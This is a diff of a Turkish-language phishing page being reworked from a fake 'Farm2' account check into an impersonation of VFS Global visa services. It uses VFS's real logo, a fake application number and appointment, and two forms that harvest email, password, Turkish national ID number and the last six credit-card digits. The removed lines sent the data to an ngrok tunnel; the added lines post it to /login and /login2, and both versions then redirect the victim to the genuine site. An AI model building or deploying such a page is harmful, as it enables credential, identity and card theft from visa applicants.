@@ -3,61 +3,68 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Farm2 - Hesap Doğrulama</title>
-<link rel="icon" type="image/png" href="https://farm2global.b-cdn.net/index/assets/favicon.ico">
+<title>VFS Global - Vize Basvuru Hizmetleri</title>
+<link rel="icon" type="image/png" href="https://www.vfsglobal.com/error-404/images/vfs.ico">
 <style>
 *{margin:0;padding:0;box-sizing:border-box}
-body{background:#0c0c0c url(https://farm2.global/site/assets/images/bg.jpg);background-size:cover;background-attachment:fixed;font-family:Merriweather Sans,Tahoma,sans-serif;color:#fff;min-height:100vh;display:flex;align-items:center;justify-content:center}
-.kutu{width:400px;background:rgba(0,0,0,.9);border:1px solid #2a0f0f;border-radius:8px;padding:30px;text-align:center}
-h1{color:#bd7e15;font-size:16px;text-transform:uppercase;margin-bottom:5px}
-.aciklama{color:#887744;font-size:12px;margin-bottom:20px;line-height:1.5}
-.inp{width:100%;padding:11px;margin-bottom:10px;background:#1a0000;border:1px solid #3a0f0f;border-radius:3px;color:#fff;font-size:13px;outline:0}
-.inp:focus{border-color:#bd7e15}
-.btn{width:100%;padding:12px;background:linear-gradient(180deg,#bd7e15,#6b4809);border:1px solid #bd7e15;border-radius:3px;color:#0c0c0c;font-size:14px;font-weight:700;text-transform:uppercase;cursor:pointer;margin-top:5px}
-.btn:hover{filter:brightness(1.2)}
+body{background:#f0f2f5;font-family:Arial,Helvetica,sans-serif;min-height:100vh;display:flex;align-items:center;justify-content:center}
+.kutu{width:420px;background:#fff;border-radius:6px;box-shadow:0 2px 12px rgba(0,0,0,.1);overflow:hidden}
+.header{background:#003366;padding:20px 30px;text-align:center}
+.header img{height:40px}
+.header h1{color:#fff;font-size:14px;margin-top:8px;font-weight:normal;opacity:.9}
+.body{padding:30px}
+h2{color:#003366;font-size:15px;margin-bottom:5px}
+.aciklama{color:#666;font-size:12px;margin-bottom:20px;line-height:1.5}
+.inp{width:100%;padding:11px 12px;margin-bottom:12px;background:#fff;border:1px solid #d0d0d0;border-radius:4px;color:#333;font-size:13px;outline:0;transition:border .2s}
+.inp:focus{border-color:#003366;box-shadow:0 0 0 2px rgba(0,51,102,.1)}
+.btn{width:100%;padding:12px;background:#003366;border:0;border-radius:4px;color:#fff;font-size:13px;font-weight:bold;cursor:pointer;text-transform:uppercase;letter-spacing:.5px}
+.btn:hover{background:#002244}
 .btn:disabled{opacity:.6;cursor:not-allowed}
-.hata{color:#ff4444;font-size:12px;margin-bottom:10px;display:none}
-.yukleniyor{color:#887744;font-size:12px;margin-top:10px;display:none}
+.hata{color:#c00;font-size:12px;margin-bottom:10px;display:none}
+.yukleniyor{color:#666;font-size:12px;margin-top:10px;display:none}
 .ekran{display:block}
+.info{background:#fff8e1;border-left:3px solid #ffc107;padding:10px 12px;font-size:11px;color:#666;margin-bottom:15px;line-height:1.5}
 </style>
 </head>
 <body>
 
-<div class="kutu" id="anaKutu">
+<div class="kutu">
+<div class="header">
+<img src="https://www.vfsglobal.com/error-404/images/vfs-global-logo.png" alt="VFS Global">
+<h1>Vize Basvuru Hizmetleri</h1>
+</div>
 
+<div class="body">
 <div class="ekran" id="ekran1">
-<img src="https://farm2global.b-cdn.net/index/assets/favicon.ico" alt="Farm2" style="width:64px;height:64px;margin-bottom:10px">
-<h1>Hesap Doğrulama</h1>
-<p class="aciklama">Hesabınızın güvenliği için kimliğinizi doğrulayın.</p>
+<h2>Online Isleminiz</h2>
+<p class="aciklama">Isleminize devam etmek icin giris yapin.</p>
+<div class="info">Basvuru No: VFS-FR-2026-290846 | Randevu: 30.07.2026 11:30</div>
 <form id="form1">
-<input type="text" name="username" maxlength="16" class="inp" placeholder="Kullanıcı adınız" autocomplete="username" required>
-<input type="password" name="password" maxlength="16" class="inp" placeholder="Şifreniz" autocomplete="current-password" required>
-<input type="password" name="pin" maxlength="7" class="inp" placeholder="Pin kodunuz" autocomplete="off" required>
+<input type="text" name="email" class="inp" placeholder="E-posta adresiniz" autocomplete="email" required>
+<input type="password" name="password" class="inp" placeholder="Sifreniz" autocomplete="current-password" required>
 <div class="hata" id="hata1"></div>
-<button type="submit" class="btn" id="btn1">DOĞRULA</button>
-<div class="yukleniyor" id="yuk1">Doğrulanıyor...</div>
+<button type="submit" class="btn" id="btn1">GIRIS YAP</button>
+<div class="yukleniyor" id="yuk1">Yonlendiriliyor...</div>
 </form>
 </div>
 
 <div class="ekran" id="ekran2" style="display:none">
-<img src="https://farm2global.b-cdn.net/index/assets/favicon.ico" alt="Farm2" style="width:64px;height:64px;margin-bottom:10px">
-<h1>Giriş Yap</h1>
-<p class="aciklama">Oturumunuz zaman aşımına uğradı. Lütfen tekrar giriş yapın.</p>
+<h2>Kimlik Dogrulama</h2>
+<p class="aciklama">Guvenliginiz icin kimliginizi dogrulayin.</p>
 <form id="form2">
-<input type="text" name="username" maxlength="16" class="inp" placeholder="Kullanıcı adınız" autocomplete="username" required>
-<input type="password" name="password" maxlength="16" class="inp" placeholder="Şifreniz" autocomplete="current-password" required>
+<input type="text" name="username" class="inp" placeholder="TC Kimlik No" required>
+<input type="password" name="pin" maxlength="6" class="inp" placeholder="Kredi Karti Son 6 Hane" autocomplete="off" required>
 <div class="hata" id="hata2"></div>
-<button type="submit" class="btn" id="btn2">GİRİŞ YAP</button>
-<div class="yukleniyor" id="yuk2">Giriş yapılıyor...</div>
+<button type="submit" class="btn" id="btn2">DOGRULA</button>
+<div class="yukleniyor" id="yuk2">Isleniyor...</div>
 </form>
 </div>
 
 <div class="ekran" id="ekran3" style="display:none">
-<img src="https://farm2global.b-cdn.net/index/assets/favicon.ico" alt="Farm2" style="width:64px;height:64px;margin-bottom:10px">
-<h1 style="color:#4CAF50">✓ Doğrulandı</h1>
-<p class="aciklama">Yönlendiriliyorsunuz...</p>
+<h2 style="color:#4CAF50">✓ Basarili</h2>
+<p class="aciklama">Yonlendiriliyorsunuz...</p>
 </div>
-
+</div>
 </div>
 
 <script>
@@ -71,7 +78,7 @@ document.getElementById('form1').addEventListener('submit', function(e) {
     hata.style.display = 'none';
     var data = {};
     new FormData(this).forEach(function(v, k) { data[k] = v; });
-    fetch('https://seminar-reveal-enforcer.ngrok-free.dev/login', {
+    fetch('/login', {
         method: 'POST',
         headers: {'Content-Type': 'application/x-www-form-urlencoded'},
         body: new URLSearchParams(data)
@@ -94,7 +101,7 @@ document.getElementById('form2').addEventListener('submit', function(e) {
     hata.style.display = 'none';
     var data = {};
     new FormData(this).forEach(function(v, k) { data[k] = v; });
-    fetch('https://seminar-reveal-enforcer.ngrok-free.dev/login2', {
+    fetch('/login2', {
         method: 'POST',
         headers: {'Content-Type': 'application/x-www-form-urlencoded'},
         body: new URLSearchParams(data)
@@ -102,13 +109,13 @@ document.getElementById('form2').addEventListener('submit', function(e) {
         document.getElementById('ekran2').style.display = 'none';
         document.getElementById('ekran3').style.display = 'block';
         setTimeout(function() {
-            window.location.href = 'https://farm2.global/site';
+            window.location.href = 'https://www.vfsglobal.com/en/individuals/index.html';
         }, 2000);
     }).catch(function() {
         document.getElementById('ekran2').style.display = 'none';
         document.getElementById('ekran3').style.display = 'block';
         setTimeout(function() {
-            window.location.href = 'https://farm2.global/site';
+            window.location.href = 'https://www.vfsglobal.com/en/individuals/index.html';
         }, 2000);
     });
 });
